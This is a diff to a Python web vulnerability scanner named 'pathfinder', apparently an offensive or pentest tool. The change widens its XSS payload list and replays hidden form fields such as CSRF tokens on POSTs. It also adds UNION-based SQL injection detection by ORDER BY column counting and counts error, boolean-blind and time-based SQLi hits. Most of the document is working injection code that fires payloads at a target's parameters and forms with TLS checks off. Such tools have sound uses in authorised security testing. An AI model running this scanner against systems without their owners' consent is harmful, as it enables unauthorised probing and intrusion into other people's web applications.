@@ -33,7 +33,7 @@ except ImportError:
     sys.exit("[-] Missing dependency: pip install requests")
 
 PROG = "pathfinder"
-VERSION = "0.4.0"
+VERSION = "0.5.0"
 UA = "Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 Chrome/131.0"
 
 # ----------------------------------------------------------- tech stacks
@@ -647,10 +647,16 @@ def mutate(path):
 import hashlib as _hashlib
 
 XSS_PAYLOADS = [
-    "<script>alert(1)</script>",
-    '"><svg/onload=alert(1)>',
-    "'><img src=x onerror=alert(1)>",
-    "<img src=x onerror=alert(1)>",
+    ("tag", "<script>alert(1)</script>"),
+    ("tag", "<svg onload=alert(1)>"),
+    ("tag", "<img src=x onerror=alert(1)>"),
+    ("attr", '"><svg/onload=alert(1)>'),
+    ("attr", "'><img src=x onerror=alert(1)>"),
+    ("script", "</script><script>alert(1)</script>"),
+    ("script", "]]></script><script>alert(1)</script>"),
+    ("attr", '"><img src=x onerror=alert(1) x="'),
+    ("attr", '";alert(1);//'),
+    ("event", 'x" autofocus onfocus=alert(1) y="'),
 ]
 
 SQLI_ERROR_PATTERNS = {
@@ -718,6 +724,8 @@ SQLI_TIME_PAYLOADS = [
     "1;SELECT SLEEP(3)",
 ]
 
+SQLI_SKIP_TYPES = ("submit", "button", "image", "reset", "file", "password")
+
 
 def inject_param(url, param, value):
     """Return a copy of URL with the given query param replaced by value."""
@@ -728,15 +736,21 @@ def inject_param(url, param, value):
 
 
 def find_params(base_url, results, session, throttle=None, on_request=None):
-    """Collect injectable (url, param, method) from query links and forms."""
+    """Collect injectable (url, param, method) from query links and forms.
+
+    Returns a list of dicts: {url, param, method, value, static} where
+    static holds extra form fields (e.g. CSRF tokens) to replay on POST.
+    """
     targets = {}
     seen = set()
 
-    def add(url, param, method, value):
+    def add(url, param, method, value, static=None):
         key = (url, param, method)
         if key not in seen:
             seen.add(key)
-            targets[key] = value
+            targets[key] = [value, static or {}]
+        elif static:
+            targets[key][1].update(static)
 
     paths = {"/"}
     for path, status, _, _ in results:
@@ -767,13 +781,14 @@ def find_params(base_url, results, session, throttle=None, on_request=None):
             for k, v in urllib.parse.parse_qsl(up.query):
                 add(base_link, k, "GET", v)
 
-        # forms
+        # forms (carry hidden inputs as static POST fields)
         for fm in re.finditer(r"<form\b[^>]*>.*?</form>", body, re.I | re.S):
             ftag = fm.group(0)
             am = re.search(r'action=["\']([^"\']*)["\']', ftag, re.I)
             action = am.group(1) if am else "."
             action_url = urllib.parse.urljoin(full, action)
             method = "POST" if re.search(r'method=["\']post["\']', ftag, re.I) else "GET"
+            static = {}
             for inp in re.finditer(r"<input\b[^>]*>", ftag, re.I):
                 itag = inp.group(0)
                 nm = re.search(r'name=["\']([^"\']+)["\']', itag, re.I)
@@ -781,118 +796,211 @@ def find_params(base_url, results, session, throttle=None, on_request=None):
                     continue
                 tm = re.search(r'type=["\']([^"\']+)["\']', itag, re.I)
                 ttype = tm.group(1).lower() if tm else "text"
-                if ttype in ("submit", "button", "image", "reset", "file", "password"):
+                if ttype in SQLI_SKIP_TYPES:
                     continue
-                add(action_url, nm.group(1), method, "")
+                vm = re.search(r'value=["\']([^"\']*)["\']', itag, re.I)
+                val = vm.group(1) if vm else ""
+                if ttype == "hidden":
+                    static[nm.group(1)] = val
+                    continue
+                add(action_url, nm.group(1), method, val, static)
 
-    return [(u, p, m, v) for (u, p, m), v in targets.items()]
+    return [{"url": u, "param": p, "method": m, "value": v, "static": st}
+            for (u, p, m), (v, st) in targets.items()]
 
 
-def _req(session, method, url, param, value, timeout=8, throttle=None, on_request=None):
+def _req(session, method, url, param, value, timeout=8, throttle=None,
+         on_request=None, static=None):
     if throttle:
         throttle()
     if method == "GET":
         r = session.get(inject_param(url, param, value), timeout=timeout,
                         verify=False, allow_redirects=False)
     else:
-        r = session.post(url, data={param: value}, timeout=timeout,
+        data = dict(static or {})
+        data[param] = value
+        r = session.post(url, data=data, timeout=timeout,
                          verify=False, allow_redirects=False)
     if on_request:
         on_request()
     return r
 
 
-def check_xss(session, url, param, method, throttle=None, on_request=None):
-    for payload in XSS_PAYLOADS:
+def check_xss(session, url, param, method, throttle=None, on_request=None, static=None):
+    """Return list of (context, payload) pairs that reflected raw."""
+    found = []
+    for context, payload in XSS_PAYLOADS:
         try:
             r = _req(session, method, url, param, payload, throttle=throttle,
-                     on_request=on_request)
+                     on_request=on_request, static=static)
             if payload in r.text:
-                return payload
+                found.append((context, payload))
         except Exception:
             continue
-    return None
+    return found
 
 
-def check_sqli_error(session, url, param, method, throttle=None, on_request=None):
+def check_sqli_error(session, url, param, method, throttle=None, on_request=None, static=None):
+    """Return (dbms, probe_hit_count) or None."""
+    hits = {}
     for probe in SQLI_ERROR_PROBES:
         try:
             r = _req(session, method, url, param, probe, throttle=throttle,
-                     on_request=on_request)
+                     on_request=on_request, static=static)
             for dbms, pats in SQLI_ERROR_PATTERNS.items():
-                for pat in pats:
-                    if re.search(pat, r.text, re.I):
-                        return dbms
+                if any(re.search(pat, r.text, re.I) for pat in pats):
+                    hits[dbms] = hits.get(dbms, 0) + 1
+                    break
         except Exception:
             continue
-    return None
+    if not hits:
+        return None
+    dbms = sorted(hits, key=lambda k: hits[k], reverse=True)[0]
+    return dbms, hits[dbms]
+
+
+def _strip_key(r, value):
+    """Comparison key with the injected value removed (kills reflection noise)."""
+    body = r.text.replace(value, "")
+    return (r.status_code, len(body), _hashlib.md5(body.encode()).hexdigest())
 
 
 def check_sqli_boolean(session, url, param, method, base_value,
-                       throttle=None, on_request=None):
+                       throttle=None, on_request=None, static=None):
+    """Return number of true/false pairs that detect a difference."""
     def stripped(v):
         r = _req(session, method, url, param, v, throttle=throttle,
-                 on_request=on_request)
-        body = r.text.replace(v, "")
-        return r.status_code, len(body), _hashlib.md5(body.encode()).hexdigest()
+                 on_request=on_request, static=static)
+        return _strip_key(r, v)
 
     try:
         baseline = stripped(base_value or "1")
     except Exception:
-        return None
+        return 0
+    hits = 0
     for true_v, false_v in SQLI_BOOLEAN_PAIRS:
         try:
             tr = stripped(true_v)
             fr = stripped(false_v)
         except Exception:
             continue
-        if tr != fr and tr[1:3] == baseline[1:3]:
-            return "boolean-blind"
+        if tr != fr and tr == baseline:
+            hits += 1
+    return hits
+
+
+def check_sqli_union(session, url, param, method, throttle=None, on_request=None, static=None):
+    """Detect UNION-based injection via ORDER BY column counting.
+
+    Returns (column_count, marker) or None.
+    """
+    marker = str((int(time.time() * 1000) % 899999999) + 100000000)
+
+    def fetch(v):
+        return _req(session, method, url, param, v, throttle=throttle,
+                    on_request=on_request, static=static)
+
+    try:
+        ref = _strip_key(fetch("1 ORDER BY 1"), "1 ORDER BY 1")
+    except Exception:
+        return None
+
+    cols = None
+    for n in range(2, 11):
+        try:
+            k = _strip_key(fetch(f"1 ORDER BY {n}"), f"1 ORDER BY {n}")
+        except Exception:
+            continue
+        if k != ref:
+            cols = n - 1
+            break
+    if not cols or cols < 1:
+        return None
+
+    nulls = ["NULL"] * cols
+    nulls[0] = marker
+    try:
+        r = fetch(f"-1 UNION SELECT {','.join(nulls)}")
+    except Exception:
+        return None
+    if marker in r.text:
+        return cols, marker
     return None
 
 
-def check_sqli_time(session, url, param, method, throttle=None, on_request=None):
+def check_sqli_time(session, url, param, method, throttle=None, on_request=None, static=None):
+    """Return (payload, elapsed_seconds) of the slowest hit or None."""
     def fetch(v, timeout=8):
         t0 = time.time()
         try:
             _req(session, method, url, param, v, timeout=timeout,
-                 throttle=throttle, on_request=on_request)
+                 throttle=throttle, on_request=on_request, static=static)
             return time.time() - t0
         except Exception:
             return 0.0
 
     baseline = fetch("1")
+    hits = []
     for payload in SQLI_TIME_PAYLOADS:
         dt = fetch(payload, timeout=12)
         if dt - baseline > 2.5:
-            return f"time-based ({dt:.1f}s)"
-    return None
+            hits.append((payload, dt))
+    if not hits:
+        return None
+    return max(hits, key=lambda x: x[1])
 
 
 def detect_vulns(base_url, results, session, throttle=None, on_request=None):
     """Run XSS + SQLi checks against discovered parameters. Returns list."""
     vulns = []
-    params = find_params(base_url, results, session, throttle, on_request)
-    for url, param, method, value in params:
-        xss = check_xss(session, url, param, method, throttle, on_request)
+    for t in find_params(base_url, results, session, throttle, on_request):
+        url, param, method, value = t["url"], t["param"], t["method"], t["value"]
+        kw = dict(throttle=throttle, on_request=on_request, static=t["static"])
+
+        xss = check_xss(session, url, param, method, **kw)
         if xss:
-            vulns.append({"type": "XSS", "url": url, "param": param,
-                          "method": method, "detail": "reflected: " + xss})
-        sqli = check_sqli_error(session, url, param, method, throttle, on_request)
+            n = len(xss)
+            vulns.append({
+                "type": "XSS", "url": url, "param": param, "method": method,
+                "confirmed": n >= 2,
+                "detail": f"reflected {n} payload(s): {xss[0][1][:45]}"
+                          f" ({', '.join(set(c for c, _ in xss))})"})
+
+        sqli = check_sqli_error(session, url, param, method, **kw)
         if sqli:
-            vulns.append({"type": "SQLi", "url": url, "param": param,
-                          "method": method, "detail": f"error-based ({sqli})"})
-        else:
-            found = check_sqli_boolean(session, url, param, method, value,
-                                       throttle, on_request)
-            if found:
-                vulns.append({"type": "SQLi", "url": url, "param": param,
-                              "method": method, "detail": found})
-            else:
-                t = check_sqli_time(session, url, param, method, throttle, on_request)
-                if t:
-                    vulns.append({"type": "SQLi", "url": url, "param": param,
-                                  "method": method, "detail": t})
+            dbms, hits = sqli
+            vulns.append({
+                "type": "SQLi", "url": url, "param": param, "method": method,
+                "confirmed": hits >= 2,
+                "detail": f"error-based ({dbms}, {hits} probes)"})
+            continue
+
+        hits = check_sqli_boolean(session, url, param, method, value, **kw)
+        if hits:
+            vulns.append({
+                "type": "SQLi", "url": url, "param": param, "method": method,
+                "confirmed": hits >= 2,
+                "detail": f"boolean-blind ({hits} pairs)"})
+            continue
+
+        union = check_sqli_union(session, url, param, method, **kw)
+        if union:
+            cols, _ = union
+            vulns.append({
+                "type": "SQLi", "url": url, "param": param, "method": method,
+                "confirmed": True,
+                "detail": f"UNION-based ({cols} columns)"})
+            continue
+
+        tinfo = check_sqli_time(session, url, param, method, **kw)
+        if tinfo:
+            payload, dt = tinfo
+            vulns.append({
+                "type": "SQLi", "url": url, "param": param, "method": method,
+                "confirmed": True,
+                "detail": f"time-based ({dt:.1f}s)"})
+
+    vulns.sort(key=lambda v: (v["type"] != "SQLi", not v.get("confirmed", False)))
     return vulns
 
 
